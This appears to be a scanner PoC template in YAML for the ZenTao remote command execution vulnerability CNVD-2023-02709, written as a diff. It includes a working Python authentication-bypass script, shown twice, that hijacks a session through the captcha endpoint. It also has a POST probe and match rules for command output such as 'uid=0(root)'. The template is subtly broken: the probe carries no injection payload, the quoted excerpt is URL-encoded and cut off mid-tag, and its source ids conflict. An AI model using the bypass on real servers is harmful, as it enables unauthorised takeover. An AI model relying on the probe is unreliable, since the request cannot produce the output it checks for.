@@ -1,0 +1,143 @@
+Id:
+VulnIde: 'vuln-Tss-6117'
+Name: '禅道 项目管理系统远程命令执行漏洞 CNVD-2023-02709'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/shandao/www/index.php?m=repo&f=create&objectID=0&tid=rmqcl0ss'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/109.0
+      Accept: application/json, text/javascript, */*; q=0.01
+      Referer: http://127.0.0.1:8081/shandao/www/index.php?m=repo&f=create&objectID=0&tid=rmqcl0ss
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      X-Requested-With: XMLHttpRequest
+      Cookie: lang=zh-cn; device=desktop; theme=default; tab=devops; preCaseLibID=1; lastCaseLib=1; checkedItem=; goback=%7B%22devops%22%3A%22http%3A%5C%2F%5C%2F127.0.0.1%3A8081%5C%2Fshandao%5C%2Fwww%5C%2Findex.php%3Fm%3Drepo%26f%3Dbrowse%26repoID%3D1%26branchID%3D%26objectID%3D0%26tid%3Dvwy3ton6%22%7D; zentaosid=r3094u5448167shtdrur4c7b6q; repoBranch=master; windowWidth=1453; windowHeight=844
+    PostData: |-
+      product%5B%5D=1&SCM=Gitlab&serviceProject=wangnima&name=wangnima2333&path=&encoding=utf-8&client=&account=&password=&encrypt=base64&desc=&uid=63e4a18218a68
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】禅道 项目管理系统远程命令执行漏洞 CNVD-2023-02709
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E禅道 项目管理系统远程命令执行漏洞 CNVD-2023-02709%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3E禅道项目管理系统存在远程命令执行漏洞，该漏洞源于在认证过程中未正确退出程序，导致了认证绕过，并且后台中有多种执行命令的方式，攻击者可利用该漏洞在目标服务器上注入任意命令，实现未授权接管服务器。%3C/p%3E
+  %3Ch2%3E漏洞影响%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E杭州易软共创网络科技有限公司 禅道项目管理系统 >=17.4，<=18.0.beta1（开源版）
+  杭州易软共创网络科技有限公司 禅道项目管理系统 >=7.4，<=8.0.beta1（企业版）
+  杭州易软共创网络科技有限公司 禅道项目管理系统 >=3.4，<=4.0.beta1（旗舰版）
+  %3C/pre%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E权限绕过：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eimport requests
+  header={
+   'User-Agent':'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.5408.146 Safari/537.36',
+  }
+  def bypasscookie(url,session):
+   target=url+"/index.php?m=misc&f=captcha&sessionVar=user"
+   r=session.get(target,headers=header)
+   zentaosid=r.cookies.get_dict()['zentaosid']
+   print(zentaosid)
+   header["Cookie"]="zentaosid="+zentaosid
+   resp=session.get(url+"/index.php?m=my&f=index",headers=header)
+   if "/shandao/www/index.php?m=user&f=login" not in resp.text:
+   print("绕过登陆验证")
+   else:
+   print("无法绕过验证")
+  if __name__ == '__main__':
+   url="http://127.0.0.1:8081/shandao/www/"
+   session=requests.Session()
+   bypasscookie(url,session)
+  %3C/pre%3E
+  %3Cp%3E后台RCE：%3C/p
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-11438）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111438
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 禅道 项目管理系统远程命令执行漏洞 CNVD-2023-02709
+    Description: |
+      【语料描述】禅道 项目管理系统远程命令执行漏洞 CNVD-2023-02709
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E禅道 项目管理系统远程命令执行漏洞 CNVD-2023-02709%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3E禅道项目管理系统存在远程命令执行漏洞，该漏洞源于在认证过程中未正确退出程序，导致了认证绕过，并且后台中有多种执行命令的方式，攻击者可利用该漏洞在目标服务器上注入任意命令，实现未授权接管服务器。%3C/p%3E
+      %3Ch2%3E漏洞影响%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E杭州易软共创网络科技有限公司 禅道项目管理系统 >=17.4，<=18.0.beta1（开源版）
+      杭州易软共创网络科技有限公司 禅道项目管理系统 >=7.4，<=8.0.beta1（企业版）
+      杭州易软共创网络科技有限公司 禅道项目管理系统 >=3.4，<=4.0.beta1（旗舰版）
+      %3C/pre%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E权限绕过：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eimport requests
+      header={
+       'User-Agent':'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.5408.146 Safari/537.36',
+      }
+      def bypasscookie(url,session):
+       target=url+"/index.php?m=misc&f=captcha&sessionVar=user"
+       r=session.get(target,headers=header)
+       zentaosid=r.cookies.get_dict()['zentaosid']
+       print(zentaosid)
+       header["Cookie"]="zentaosid="+zentaosid
+       resp=session.get(url+"/index.php?m=my&f=index",headers=header)
+       if "/shandao/www/index.php?m=user&f=login" not in resp.text:
+       print("绕过登陆验证")
+       else:
+       print("无法绕过验证")
+      if __name__ == '__main__':
+       url="http://127.0.0.1:8081/shandao/www/"
+       session=requests.Session()
+       bypasscookie(url,session)
+      %3C/pre%3E
+      %3Cp%3E后台RCE：%3C/p
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-11438）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-11438)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-11438). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
